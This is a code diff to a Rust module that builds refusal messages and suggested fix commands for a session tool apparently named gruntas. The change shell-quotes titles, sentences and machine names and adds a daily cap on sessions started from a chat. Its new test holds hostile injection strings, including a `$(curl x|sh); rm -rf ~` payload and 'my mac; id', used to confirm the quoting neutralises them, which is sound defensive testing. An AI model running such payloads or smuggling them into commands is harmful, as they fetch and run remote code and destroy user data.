@@ -6,10 +6,17 @@
 //! The lines follow D19: no ids, paths, accounts or models. The machine is
 //! named only when the work is queued, or the machine is asleep.
 //!
+//! A fix's command is run as it is, pasted or by a script reading
+//! `fix_command`. Anything in it that came from someone else (a title, a
+//! sentence, a machine's name) is one single-quoted shell word
+//! (`shell::operand`), never put between double quotes: a title is a
+//! person's sentence, and on a chat start an unsigned one.
+//!
 //! An older side reading a code it does not know ([`Failure::of`] is none)
 //! still has the line and the fix to show.
 
 use super::Harness;
+use crate::shell::operand;
 use schemars::JsonSchema;
 use serde::{Deserialize, Serialize};
 
@@ -20,13 +27,16 @@ pub enum Failure {
     NoClone,
     /// The project's clone is not trusted.
     Untrusted,
-    /// The work waits on a machine for a free slot.
+    /// The work waits on a machine for a free slot. Said beside a
+    /// `started` decision (`SessionRef::notice`), not as a refusal: the
+    /// work is accepted (D8).
     Queued,
     /// The harness is not signed in.
     NotSignedIn,
-    /// The project is not opted in to sessions started from a sentence.
+    /// The project is not opted in to sessions started from a chat (D13).
     NotOptedIn,
-    /// The person's cap of sessions is reached.
+    /// The person's daily cap of sessions started from a chat is reached
+    /// (D13).
     AtCap,
     /// The machine the assistant runs on is asleep.
     AssistantAsleep,
@@ -101,7 +111,8 @@ pub fn untrusted(project: &str) -> Refusal {
     Refusal::new(Failure::Untrusted, format!("{project} is not trusted yet"), "In its clone, run", "gruntas trust")
 }
 
-/// The work waits on `machine` for a free slot.
+/// The work waits on `machine` for a free slot: the line a queued start's
+/// `SessionRef::notice` carries.
 pub fn queued(machine: &str) -> Refusal {
     Refusal::new(Failure::Queued, format!("Queued on {machine} until a session there ends"), "See what runs there", "gruntas status")
 }
@@ -116,24 +127,35 @@ pub fn not_signed_in(harness: Harness) -> Refusal {
     Refusal::new(Failure::NotSignedIn, format!("{} is not signed in", harness.name()), "Sign it in", command)
 }
 
-/// `project` is not opted in to sessions started from a sentence.
+/// The command that opts a repo in to sessions started from a chat (D13):
+/// run at a terminal, in the repo's clone; stored on that machine, never in
+/// the repo. U08 implements exactly this command.
+pub const OPT_IN_COMMAND: &str = "gruntas trust --chat";
+
+/// `project` is not opted in to sessions started from a chat (D13).
 pub fn not_opted_in(project: &str) -> Refusal {
-    Refusal::new(Failure::NotOptedIn, format!("{project} does not take new sessions yet"), "In its clone, opt it in", "gruntas config set direction.start on")
+    Refusal::new(Failure::NotOptedIn, format!("{project} does not take sessions from a chat yet"), "At a terminal, in its clone, run", OPT_IN_COMMAND)
 }
 
-/// The person's cap of `cap` sessions is reached.
-pub fn at_cap(cap: usize) -> Refusal {
-    Refusal::new(Failure::AtCap, format!("You are at your cap of {cap} sessions"), "See them, and end one", "gruntas status")
+/// The most sessions a person starts from a chat in a day, counted by the
+/// machine that runs the work (D13, assumed).
+pub const CHAT_STARTS_A_DAY: usize = 20;
+
+/// The person has started `cap` sessions from a chat today (D13): the one
+/// fix is to start `sentence` at a terminal, which the cap does not count.
+pub fn at_cap(cap: usize, sentence: &str) -> Refusal {
+    let sentence = crate::lists::clean(sentence);
+    Refusal::new(Failure::AtCap, format!("You started {cap} sessions from a chat today"), "Start it at a terminal", format!("gruntas sessions new {}", operand(&sentence)))
 }
 
 /// `machine`, where the assistant runs, is asleep.
 pub fn assistant_asleep(machine: &str) -> Refusal {
-    Refusal::new(Failure::AssistantAsleep, format!("{machine} is asleep, and the assistant runs there"), "Wake it", format!("gruntas machines wake {machine}"))
+    Refusal::new(Failure::AssistantAsleep, format!("{machine} is asleep, and the assistant runs there"), "Wake it", format!("gruntas machines wake {}", operand(machine)))
 }
 
 /// The session `title` crashed, its work kept.
 pub fn crashed(title: &str) -> Refusal {
-    Refusal::new(Failure::Crashed, format!("{title} stopped. Its work is kept"), "Pick it up again", format!("gruntas sessions attach \"{title}\""))
+    Refusal::new(Failure::Crashed, format!("{title} stopped. Its work is kept"), "Pick it up again", format!("gruntas sessions attach {}", operand(title)))
 }
 
 /// Every account is out of usage, until `until` when it is known.
@@ -152,7 +174,7 @@ pub fn example(f: Failure) -> Refusal {
         Failure::Queued => queued("studio"),
         Failure::NotSignedIn => not_signed_in(Harness::Codex),
         Failure::NotOptedIn => not_opted_in("gruntas"),
-        Failure::AtCap => at_cap(6),
+        Failure::AtCap => at_cap(CHAT_STARTS_A_DAY, "fix the login test in gruntas"),
         Failure::AssistantAsleep => assistant_asleep("studio"),
         Failure::Crashed => crashed("Fix the login test"),
         Failure::OutOfUsage => out_of_usage(Some("18:30")),
@@ -181,6 +203,21 @@ mod tests {
             assert!(not_signed_in(h).line.starts_with(h.name()));
         }
         assert_eq!(out_of_usage(None).line, "Every account is out of usage");
+        assert_eq!(example(Failure::AtCap).fix.command, "gruntas sessions new 'fix the login test in gruntas'");
+        assert_eq!(example(Failure::NotOptedIn).fix.command, OPT_IN_COMMAND);
+    }
+
+    /// A title, sentence or machine name from someone else is one
+    /// single-quoted shell word in a fix: nothing in it runs.
+    #[test]
+    fn d18_a_fix_quotes_what_it_was_handed() {
+        let hostile = "fix \"x\" `id` $(curl x|sh); rm -rf ~ 'y'";
+        let quoted = "'fix \"x\" `id` $(curl x|sh); rm -rf ~ '\\''y'\\'''";
+        assert_eq!(crashed(hostile).fix.command, format!("gruntas sessions attach {quoted}"));
+        assert_eq!(at_cap(20, hostile).fix.command, format!("gruntas sessions new {quoted}"));
+        assert_eq!(assistant_asleep("my mac; id").fix.command, "gruntas machines wake 'my mac; id'");
+        assert_eq!(crashed("--all of it").fix.command, "gruntas sessions attach -- '--all of it'");
+        assert_eq!(at_cap(20, "fix\nit\u{1b}[2J").fix.command, "gruntas sessions new 'fix it[2J'", "one line, no control");
     }
 
     /// D19: the machine is named only when queued or asleep.
